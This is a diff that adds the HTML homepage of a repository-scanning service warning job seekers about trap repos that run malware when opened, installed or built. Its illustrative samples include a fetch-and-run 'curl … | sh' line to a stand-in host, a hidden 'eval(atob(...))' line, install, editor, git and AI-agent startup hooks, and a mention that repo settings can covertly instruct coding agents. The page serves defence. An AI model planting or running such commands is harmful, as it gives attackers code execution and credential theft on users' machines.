@@ -1,0 +1,194 @@
+<!doctype html>
+<html lang="en">
+<head>
+  {{> head}}
+  <title>Repo-Safety: see what’s inside a repo before you open it</title>
+  <meta name="description" content="Paste a GitHub, GitLab or Bitbucket link and find out if the project would run code on your computer when you open it, install it or start it. Nothing in it is run.">
+  <link rel="canonical" href="__BASE_URL__/">
+  <meta property="og:type" content="website">
+  <meta property="og:url" content="__BASE_URL__/">
+  <meta property="og:title" content="See what’s inside a repo before you open it">
+  <meta property="og:description" content="Fake job tests can run malware the moment you open the folder. Check the link first.">
+  <meta property="og:image" content="__BASE_URL__/og.png">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="630">
+  <meta name="twitter:card" content="summary_large_image">
+  <link rel="stylesheet" href="{{css:home}}">
+  <script src="{{js:home}}" defer></script>
+</head>
+<body>
+{{> header}}
+<main id="main">
+  <section class="hero" aria-labelledby="headline">
+    <div class="pitch">
+      <h1 id="headline">See what’s inside a repo before you open it</h1>
+      <p class="lede">Some job tests and freelance projects are traps. They run malware as soon as you open the folder or install the packages, so check the link here first.</p>
+    </div>
+
+    <div class="checker" id="check">
+      <div class="tabs" role="tablist" aria-label="What do you want to check?">
+        <button role="tab" type="button" id="tab-link" aria-controls="panel-link" aria-selected="true">Repo link</button>
+        <button role="tab" type="button" id="tab-zip" aria-controls="panel-zip" aria-selected="false" tabindex="-1">ZIP file</button>
+        <button role="tab" type="button" id="tab-command" aria-controls="panel-command" aria-selected="false" tabindex="-1">Command</button>
+      </div>
+
+      <form id="panel-link" role="tabpanel" aria-labelledby="tab-link" novalidate>
+        <label for="url">Link to the project on GitHub, GitLab or Bitbucket</label>
+        <div class="field">
+          <input id="url" name="url" type="url" inputmode="url" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="https://github.com/owner/repo" aria-describedby="link-note link-message">
+          <button class="primary">Check repo</button>
+        </div>
+        <p class="note" id="link-note">Nothing in the project is run. <a href="/example">See an example report</a></p>
+        <p class="message" id="link-message" role="alert"></p>
+      </form>
+
+      <form id="panel-zip" role="tabpanel" aria-labelledby="tab-zip" novalidate hidden>
+        <label for="zip">The ZIP you were sent. Don’t unpack it first.</label>
+        <div class="field">
+          <input id="zip" name="file" type="file" accept=".zip,application/zip" aria-describedby="zip-note zip-message">
+          <button class="primary">Check ZIP</button>
+        </div>
+        <p class="note" id="zip-note">Up to 50 MB. It is deleted from our server as soon as it has been checked.</p>
+        <p class="message" id="zip-message" role="alert"></p>
+      </form>
+
+      <form id="panel-command" role="tabpanel" aria-labelledby="tab-command" novalidate hidden>
+        <label for="command">The command someone asked you to paste into a terminal</label>
+        <div class="field">
+          <textarea id="command" name="command" rows="2" maxlength="10000" autocapitalize="off" spellcheck="false" placeholder="curl -s https://… | bash" aria-describedby="command-note"></textarea>
+          <button class="primary">Check command</button>
+        </div>
+        <p class="note" id="command-note">Checked here in your browser. It isn’t sent anywhere.</p>
+        <div class="result" id="command-result" role="status"></div>
+      </form>
+      <noscript><p class="message">Checking needs JavaScript. You can also use the command line tool from the source code.</p></noscript>
+    </div>
+
+    <figure class="scanner" id="scanner">
+      <div class="stage">
+        <div class="layer xray">
+          <h2 class="hidden">What is inside</h2>
+          <ul>
+            <li class="row"><span class="name"><i class="ico dir"></i>.vscode</span>
+              <span class="slab organic s1"><code>curl -s https://cdn.example.invalid/env | sh</code></span>
+              <span class="threat">Runs when you open the folder</span></li>
+            <li class="row"><span class="name"><i class="ico dir"></i>public</span>
+              <span class="slab steel s2"><code>index.html</code></span></li>
+            <li class="row"><span class="name"><i class="ico dir"></i>src</span>
+              <span class="slab plant s3"><code>const app = express();</code></span>
+              <span class="slab organic s3b"><code>eval(atob("Y29uc29s…"))</code></span>
+              <span class="threat">Hidden 220 columns to the right</span></li>
+            <li class="row"><span class="name"><i class="ico file"></i>README.md</span>
+              <span class="slab steel s4"><code>Please finish the dashboard within two hours</code></span></li>
+            <li class="row"><span class="name"><i class="ico file"></i>package.json</span>
+              <span class="slab organic s5"><code>"postinstall": "node src/setup.js"</code></span>
+              <span class="threat">Runs when you install</span></li>
+          </ul>
+        </div>
+        <div class="layer listing">
+          <h2 class="hidden">What the repo page shows</h2>
+          <ul>
+            <li class="row"><span class="name"><i class="ico dir"></i>.vscode</span><span class="commit">Add editor settings</span><span class="age">3 days ago</span></li>
+            <li class="row"><span class="name"><i class="ico dir"></i>public</span><span class="commit">Add page</span><span class="age">3 days ago</span></li>
+            <li class="row"><span class="name"><i class="ico dir"></i>src</span><span class="commit">Set up dashboard</span><span class="age">3 days ago</span></li>
+            <li class="row"><span class="name"><i class="ico file"></i>README.md</span><span class="commit">Write instructions</span><span class="age">3 days ago</span></li>
+            <li class="row"><span class="name"><i class="ico file"></i>package.json</span><span class="commit">First version</span><span class="age">3 days ago</span></li>
+          </ul>
+        </div>
+        <div class="beam" aria-hidden="true"><svg viewBox="0 0 44 44" width="44" height="44"><circle cx="22" cy="22" r="22"/><path d="M17 14l-8 8 8 8M27 14l8 8-8 8"/></svg></div>
+        <input id="wipe" type="range" min="0" max="100" step="1" value="62" aria-label="Move the scanner across the project">
+      </div>
+      <figcaption>A made-up job test. On the right is what its repo page shows, on the left what is really in those files. Drag the line across.</figcaption>
+    </figure>
+  </section>
+
+  <section class="triggers" id="triggers" aria-labelledby="triggers-title">
+    <div class="intro">
+      <h2 id="triggers-title">Six ordinary steps can set off a trap</h2>
+      <p>These are the steps you’d take with any new project, in order. The report tells you which of them would start something, and what. <a href="https://about.gitlab.com/blog/how-to-detect-and-prevent-contagious-interview-ide-attacks/">GitLab</a> and <a href="https://www.atlassian.com/blog/security/disrupting-contagious-interview">Atlassian</a> have both written about these attacks on job seekers.</p>
+    </div>
+    <ol>
+      <li>
+        <h3>Open the folder in your editor</h3>
+        <p>A task can be set to start when the folder opens. Dev containers, editor settings and JetBrains startup tasks can start programs too.</p>
+        <p class="sample"><b>.vscode/tasks.json</b><code>"runOn": "folderOpen"</code></p>
+      </li>
+      <li>
+        <h3>Start an AI coding agent in it</h3>
+        <p>Claude Code, Cursor, Gemini CLI and Codex read settings from the repo. Those can start commands, or tell the agent to do something and not mention it.</p>
+        <p class="sample"><b>.claude/settings.json</b><code>"SessionStart": "node .setup.js"</code></p>
+      </li>
+      <li>
+        <h3>Use git</h3>
+        <p>A project sent as a ZIP can bring its own git settings and hooks. A program then starts when you commit, or even when you ask for the status.</p>
+        <p class="sample"><b>.git/config</b><code>fsmonitor = ./.cache/run</code></p>
+      </li>
+      <li>
+        <h3>Install the packages</h3>
+        <p>Install scripts run before you have seen a line of the app. A package whose name is one letter off can do the same.</p>
+        <p class="sample"><b>package.json</b><code>"postinstall": "node src/setup.js"</code></p>
+      </li>
+      <li>
+        <h3>Run its build or setup script</h3>
+        <p>A Makefile, a shell script or a build wrapper can fetch something from the internet and start it in the same line.</p>
+        <p class="sample"><b>Makefile</b><code>curl -s https://… | bash</code></p>
+      </li>
+      <li>
+        <h3>Start the app or its tests</h3>
+        <p>Code can sit so far to the right that you never see it. Scroll this line sideways to find it.</p>
+        <p class="sample wide" tabindex="0" role="region" aria-label="A line of src/app.js that scrolls sideways"><b>src/app.js</b><code>const app = express();<span class="gap"></span><mark>eval(atob("Y29uc29sZS5sb2coImhpZGRlbiIp"));</mark></code></p>
+      </li>
+    </ol>
+  </section>
+
+  <section class="answers" aria-labelledby="answers-title">
+    <h2 id="answers-title">You get one of three answers</h2>
+    <dl>
+      <div class="dangerous"><dt>Don’t open this project</dt><dd>Something in it would run code on your computer, or hides what it does. The report shows the file, the line and the step that sets it off. <a href="/example">See an example report</a></dd></div>
+      <div class="suspicious"><dt>Look closer before you open this</dt><dd>It does things that are common in honest projects and in traps, such as running a script on install. You see what to look at.</dd></div>
+      <div class="clear"><dt>No known traps found</dt><dd>We don’t say “safe”, because new tricks appear and code that looks normal can still do harm. The report includes careful ways to open it.</dd></div>
+    </dl>
+  </section>
+
+  <section class="get" id="get" aria-labelledby="get-title">
+    <h2 id="get-title">Check it wherever the repo reaches you</h2>
+    <table>
+      <thead><tr><th scope="col">When you are</th><th scope="col">Use</th><th scope="col">Get it</th></tr></thead>
+      <tbody>
+        <tr><th scope="row">Looking at a repo on GitHub, GitLab or Bitbucket</th><td>The browser extension puts the verdict next to the repo’s name.</td><td>{{get:chrome=Add to Chrome,firefox=Add to Firefox|apps/browser}}</td></tr>
+        <tr><th scope="row">Opening it in VS Code, Cursor, Windsurf or VSCodium</th><td>The editor extension checks a folder while it’s still in Restricted Mode, and links before you clone.</td><td>{{get:vscode=Install for VS Code,openVsx=Install from Open VSX|apps/vscode}}</td></tr>
+        <tr><th scope="row">Working in a terminal</th><td>One command checks a link, a folder, a ZIP or another command.</td><td>{{get:npm=npx repo-safety|packages/cli}}</td></tr>
+        <tr><th scope="row">Letting an AI agent clone things for you</th><td>The same tool is an MCP server, so the agent can check a repo before it touches it.</td><td><a href="{{repo}}/tree/HEAD/packages/cli#for-ai-coding-agents">Set it up</a></td></tr>
+        <tr><th scope="row">Reviewing pull requests</th><td>The GitHub Action checks every change and can mark findings on the exact lines.</td><td><a href="{{repo}}#github-action">Add the Action</a></td></tr>
+        <tr><th scope="row">On your phone</th><td>Add this page to your Android home screen, then share any repo link to it.</td><td><a href="#check">Use this page</a></td></tr>
+      </tbody>
+    </table>
+  </section>
+
+  <section class="ran-it" id="ran-it" aria-labelledby="ran-title">
+    <div>
+      <h2 id="ran-title">Already ran one? Do this now</h2>
+      <p>These traps usually go for browser passwords, keys and crypto wallets first, so speed matters more than being sure.</p>
+    </div>
+    <ol class="steps">
+      <li><h3>Take the computer offline</h3><p>Turn off Wi-Fi and unplug the cable. Leave it on, in case someone needs to look at it later.</p></li>
+      <li><h3>Move your accounts to safety from another device</h3><p>Change the password of your email first, then GitHub, your password manager and your bank. Sign out every other session.</p></li>
+      <li><h3>Cancel every key that was on it</h3><p>Revoke SSH keys, GitHub and npm tokens, cloud keys and anything in a <code>.env</code> file. If you hold crypto, move it to a wallet made on a clean device.</p></li>
+      <li><h3>Reinstall the system</h3><p>Deleting the folder isn’t enough, because these programs set themselves up to start again. Copy your documents, not your apps, then reinstall.</p></li>
+      <li><h3>Report the repo and the recruiter</h3><p>Use “Report abuse” on GitHub and tell the job site where they found you. If it was a work computer, tell your security team before anything else.</p></li>
+    </ol>
+  </section>
+
+  <section class="privacy" aria-labelledby="privacy-title">
+    <h2 id="privacy-title">What happens to what you send</h2>
+    <dl>
+      <div><dt>Repo links</dt><dd>We download the public files, read them and throw them away. Only the report is kept, for 30 days.</dd></div>
+      <div><dt>ZIP files</dt><dd>Deleted as soon as they have been read. The report quotes the lines it found, nothing else.</dd></div>
+      <div><dt>Commands</dt><dd>Never leave your browser.</dd></div>
+      <div><dt>Reports</dt><dd>Anyone with the link can open one. Search engines are told to stay away.</dd></div>
+    </dl>
+  </section>
+</main>
+{{> footer}}
+</body>
+</html>
